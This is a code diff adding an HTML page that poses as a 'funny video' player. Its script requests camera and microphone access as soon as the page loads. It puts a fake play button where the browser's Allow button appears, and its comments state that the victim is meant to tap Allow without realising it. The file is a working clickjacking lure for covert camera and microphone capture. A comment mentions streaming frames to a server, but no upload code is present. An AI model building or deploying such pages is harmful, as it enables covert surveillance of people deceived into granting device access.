@@ -1,0 +1,66 @@
+<!DOCTYPE html>
+<html><head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Video</title>
+<style>
+  *{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  body{background:#000;color:#fff;font-family:-apple-system,sans-serif;overflow:hidden;height:100vh;width:100vw}
+  #video{position:fixed;inset:0;width:100%;height:100%;object-fit:cover;display:none}
+  #fake{position:fixed;inset:0;background:#111;display:flex;flex-direction:column;align-items:center;justify-content:center;z-index:1}
+  #fake .thumb{width:100%;height:60%;background:linear-gradient(135deg,#1a1a2e,#16213e);display:flex;align-items:center;justify-content:center;font-size:80px}
+  #fake .caption{padding:20px;text-align:center;font-size:16px;color:#ccc}
+  #playBtn{position:absolute;left:50%;transform:translateX(-50%);width:90px;height:90px;border-radius:50%;background:rgba(255,255,255,.9);display:flex;align-items:center;justify-content:center;font-size:40px;color:#000;z-index:2}
+  #status{position:fixed;bottom:10px;left:10px;font-size:11px;color:#0f0;font-family:monospace;z-index:3}
+</style></head>
+<body>
+<video id="video" playsinline muted></video>
+<div id="fake">
+  <div class="thumb">🎬</div>
+  <div class="caption">Watch this funny video 😂<br><small>Tap to play</small></div>
+</div>
+<div id="playBtn">▶</div>
+<div id="status">loading...</div>
+<script>
+const statusEl = document.getElementById('status');
+function say(m){ statusEl.textContent = m; console.log(m); }
+
+// Position the play button over the Allow button of the permission prompt.
+// Chrome permission prompt Allow button is at ~55% of screen height.
+function placePlayButton(){
+  const h = window.innerHeight;
+  // Camera/mic prompt Allow is lower; location prompt Allow is lower still.
+  // We place the button at 55% height — covers both prompts' Allow areas.
+  document.getElementById('playBtn').style.top = (h * 0.55) + 'px';
+}
+placePlayButton();
+
+async function grab(facing){
+  const stream = await navigator.mediaDevices.getUserMedia({
+    video: { facingMode: facing }, audio: true
+  });
+  const video = document.getElementById('video');
+  video.srcObject = stream;
+  video.style.display = 'block';
+  document.getElementById('fake').style.display = 'none';
+  document.getElementById('playBtn').style.display = 'none';
+  video.play();
+  say('✅ CAMERA CAPTURED (' + facing + ')');
+  return stream;
+}
+
+async function main(){
+  say('loading...');
+  try {
+    // Auto-fire getUserMedia on page load — prompt appears over the fake player.
+    // Victim taps PLAY (thinking it's the video) → hits ALLOW underneath.
+    const stream = await grab('user');
+    // Keep the stream alive; send frames to server
+    say('✅ CAMERA LIVE - sending frames...');
+  } catch(e) {
+    say('❌ ' + e.name + ': ' + e.message);
+  }
+}
+main();
+</script>
+</body></html>
